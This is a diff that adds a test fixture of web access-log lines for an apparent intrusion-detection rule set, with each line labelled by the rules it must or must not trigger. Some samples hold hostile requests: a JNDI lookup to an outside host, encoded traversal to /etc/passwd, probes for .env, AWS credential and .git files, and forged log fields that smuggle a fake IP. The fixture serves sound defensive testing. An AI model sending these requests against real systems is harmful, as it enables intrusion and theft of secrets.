@@ -1,0 +1,154 @@
+# expect: the rules that must match. An empty list means: recognised, but no rule may match.
+[[sample]]
+line = '192.0.2.1 - - [01/Jan/2027:10:00:00 +0000] "GET / HTTP/1.1" 200 612 "-" "Mozilla/5.0"'
+event = "request"
+fields = { ip = "192.0.2.1", path = "/", status = "200" }
+expect = []
+
+[[sample]]
+line = '2001:db8::5 - - [01/Jan/2027:10:00:00 +0000] "GET /.env?x=secret HTTP/1.1" 404 9 "-" "-"'
+event = "request"
+fields = { ip = "2001:db8::5", path = "/.env" }
+expect = ["web-env", "web-missing"]
+
+[[sample]]
+line = '192.0.2.1 - - [01/Jan/2027:10:00:00 +0000] "GET /%2e%65nv.production HTTP/2.0" 200 9 "-" "-"'
+event = "request"
+expect = ["web-env"]
+
+[[sample]]
+line = '192.0.2.1 - - [01/Jan/2027:10:00:00 +0000] "GET /docs/.environment HTTP/1.1" 200 9 "-" "-"'
+event = "request"
+expect = []
+
+# The visitor chooses the user name, the address and the browser name. None may replace the real IP.
+[[sample]]
+forged = true
+line = '192.0.2.1 - 203.0.113.9 - - [01/Jan/2020:00:00:00 +0000] x [01/Jan/2027:10:00:00 +0000] "GET /a HTTP/1.1" 401 9 "-" "-"'
+event = "request"
+fields = { ip = "192.0.2.1", path = "/a" }
+expect = []
+
+[[sample]]
+forged = true
+line = '192.0.2.1 - - [01/Jan/2027:10:00:00 +0000] "GET / HTTP/1.1" 200 9 "-" "\x22 203.0.113.9 - - [x] \x22GET /.env HTTP/1.1\x22 404 1"'
+event = "request"
+fields = { ip = "192.0.2.1", path = "/" }
+expect = []
+
+[[sample]]
+forged = true
+line = '192.0.2.1 - 203.0.113.9 - - [01/Jan/2020:00:00:00 +0000] x [01/Jan/2027:10:00:00 +0000] "\x16\x03\x01" 400 150 "-" "-"'
+event = "bad_request"
+fields = { ip = "192.0.2.1" }
+expect = ["web-not-http"]
+
+[[sample]]
+line = '192.0.2.1 - - [01/Jan/2027:10:00:00 +0000] "" 408 0 "-" "-"'
+event = "bad_request"
+expect = []
+
+[[sample]]
+line = '192.0.2.1 - - [01/Jan/2027:10:00:00 +0000] "GET /shop/.git/config HTTP/1.1" 403 9 "-" "-"'
+event = "request"
+expect = ["web-git"]
+
+[[sample]]
+line = '192.0.2.1 - - [01/Jan/2027:10:00:00 +0000] "GET /.github/logo.html HTTP/1.1" 200 9 "-" "-"'
+event = "request"
+expect = []
+
+[[sample]]
+line = '192.0.2.1 - - [01/Jan/2027:10:00:00 +0000] "GET /.aws/credentials HTTP/1.1" 403 9 "-" "-"'
+event = "request"
+expect = ["web-secrets"]
+
+[[sample]]
+line = '192.0.2.1 - - [01/Jan/2027:10:00:00 +0000] "GET /blog/aws/credentials HTTP/1.1" 200 9 "-" "-"'
+event = "request"
+expect = []
+
+[[sample]]
+line = '192.0.2.1 - - [01/Jan/2027:10:00:00 +0000] "GET /?q=$%7Bjndi:ldap://198.51.100.1/a%7D HTTP/1.1" 200 9 "-" "-"'
+event = "request"
+fields = { path = "/" }
+expect = ["web-code"]
+would_block = 1
+
+[[sample]]
+line = '192.0.2.1 - - [01/Jan/2027:10:00:00 +0000] "GET /search?q=what+is+jndi HTTP/1.1" 200 9 "-" "-"'
+event = "request"
+expect = []
+
+[[sample]]
+line = '192.0.2.1 - - [01/Jan/2027:10:00:00 +0000] "GET /read?file=..%252f..%252fetc/passwd HTTP/1.1" 200 9 "-" "-"'
+event = "request"
+expect = ["web-system-files"]
+
+[[sample]]
+line = '192.0.2.1 - - [01/Jan/2027:10:00:00 +0000] "GET /a/../b HTTP/1.1" 200 9 "-" "-"'
+event = "request"
+expect = []
+
+[[sample]]
+line = '192.0.2.1 - - [01/Jan/2027:10:00:00 +0000] "GET /redfish/v1/ HTTP/1.1" 403 9 "-" "-"'
+event = "request"
+expect = ["web-devices"]
+would_block = 5
+
+[[sample]]
+line = '192.0.2.1 - - [01/Jan/2027:10:00:00 +0000] "GET /redfishes HTTP/1.1" 200 9 "-" "-"'
+event = "request"
+expect = []
+
+[[sample]]
+line = '192.0.2.1 - - [01/Jan/2027:10:00:00 +0000] "POST /wp-login.php HTTP/1.1" 403 9 "-" "-"'
+event = "request"
+expect = ["web-wordpress"]
+
+# A real WordPress answers 200.
+[[sample]]
+line = '192.0.2.1 - - [01/Jan/2027:10:00:00 +0000] "POST /wp-login.php HTTP/1.1" 200 9 "-" "-"'
+event = "request"
+expect = []
+
+[[sample]]
+line = '192.0.2.1 - - [01/Jan/2027:10:00:00 +0000] "GET /phpmyadmin/index.php HTTP/1.1" 403 9 "-" "-"'
+event = "request"
+expect = ["web-admin-tools"]
+
+[[sample]]
+line = '192.0.2.1 - - [01/Jan/2027:10:00:00 +0000] "GET /phpmyadmin/index.php HTTP/1.1" 200 9 "-" "-"'
+event = "request"
+expect = []
+
+[[sample]]
+line = '192.0.2.1 - - [01/Jan/2027:10:00:00 +0000] "GET /@vite/client HTTP/1.1" 403 9 "-" "-"'
+event = "request"
+expect = ["web-dev-tools"]
+
+# The developer's own development website.
+[[sample]]
+line = '192.0.2.1 - - [01/Jan/2027:10:00:00 +0000] "GET /@vite/client HTTP/1.1" 200 9 "-" "-"'
+event = "request"
+expect = []
+
+[[sample]]
+line = '192.0.2.1 - - [01/Jan/2027:10:00:00 +0000] "GET /backup.sql.gz HTTP/1.1" 403 9 "-" "-"'
+event = "request"
+expect = ["web-backups"]
+
+[[sample]]
+line = '192.0.2.1 - - [01/Jan/2027:10:00:00 +0000] "GET /downloads/app.zip HTTP/1.1" 200 9 "-" "-"'
+event = "request"
+expect = []
+
+[[sample]]
+line = '192.0.2.1 - - [01/Jan/2027:10:00:00 +0000] "GET /old-page HTTP/1.1" 404 9 "-" "-"'
+event = "request"
+expect = ["web-missing"]
+
+[[sample]]
+line = '192.0.2.1 - - [01/Jan/2027:10:00:00 +0000] "GET /assets/app-4f3a.js HTTP/1.1" 404 9 "-" "-"'
+event = "request"
+expect = []
